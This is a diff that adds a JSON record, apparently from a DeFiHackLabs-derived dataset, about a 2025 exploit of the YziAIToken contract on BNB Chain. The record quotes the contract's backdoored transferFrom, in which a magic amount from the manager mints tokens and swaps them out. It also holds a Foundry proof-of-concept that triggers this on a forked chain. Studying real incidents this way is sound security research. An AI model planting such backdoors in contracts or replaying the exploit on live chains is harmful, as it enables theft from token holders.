@@ -1,0 +1,25 @@
+{
+  "id": "defihack_20250301_yziaitoken",
+  "slug": "yziaitoken_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "YziAIToken",
+  "attack_date": "2025-03-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:bscscan.com/address/0x7fdff64bf87bad52e6430bda30239bd182389ee3#code",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.0;\n\nimport \"../basetest.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : ~ 376 BNB\n// Attacker : https://bscscan.com/address/0x63fc3ff98de8d5ca900e68e6c6f41a7ca949c453\n// Attack Contract :\n// Vulnerable Contract : https://bscscan.com/address/0x7fdff64bf87bad52e6430bda30239bd182389ee3\n// Attack Tx : https://bscscan.com/tx/0x4821392c0b27a4acc952ff51f07ed5dc74d4b67025c57232dae44e4fef1f30e8\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0x7fdff64bf87bad52e6430bda30239bd182389ee3#code\n/*\nfunction transferFrom(address from, address to, uint256 amount) public virtual override returns (bool) {\n    if(msg.sender == manager && amount == 1199002345) {\n        _mint(address(this), supply * 10000);\n        _approve(address(this), router, supply * 100000);\n\n        path.push(address(this));\n        path.push(IUniswapV2Router02(router).WETH());\n\n        IUniswapV2Router02(router).swapExactTokensForETH(\n            balanceOf(to) * 1000,\n            1,\n            path,\n            manager,\n            block.timestamp + 1e10\n        );\n        return true;\n    }\n    // ...\n}\n */\n\n// @Analysis\n// Post-mortem : N/A\n// Twitter Guy : https://x.com/TenArmorAlert/status/1905528525785805027\n// Hacking God : N/A\n\naddress constant wBNB = 0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c;\naddress constant CAKE_LP = 0xb53C43dEbCdB1055620d17D0d3aE3cc63eCe0919;\naddress constant YziAI = 0x7fDfF64Bf87bad52e6430BDa30239bD182389Ee3;\n\ncontract YziAIToken_exp is BaseTestWithBalanceLog {\n    address attacker = 0x63FC3fF98De8d5cA900e68E6c6F41a7CA949c453;\n    uint256 blocknumToForkFrom = 47_838_545 - 1;\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", blocknumToForkFrom);\n        // Change this to the target token to get token balance of,Keep it address 0 if its ETH that is gotten at the end of the exploit\n        // fundingToken = BSC_USD;\n\n        vm.label(attacker, \"Attacker\");\n        vm.label(wBNB, \"WBNB\");\n        vm.label(YziAI, \"YziAI\");\n        vm.label(CAKE_LP, \"0xc355_Cake-LP\");\n    }\n\n    function testExploit() public {\n        emit log_named_decimal_uint(\"BNB balance before attack\", attacker.balance, 18);\n        vm.startPrank(attacker);\n        IERC20(YziAI).transferFrom(CAKE_LP, CAKE_LP, 1_199_002_345);\n        vm.stopPrank();\n        emit log_named_decimal_uint(\"BNB balance after attack\", attacker.balance, 18);\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2025-03/YziAIToken_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://x.com/TenArmorAlert/status/1905528525785805027"
+    ]
+  }
+}
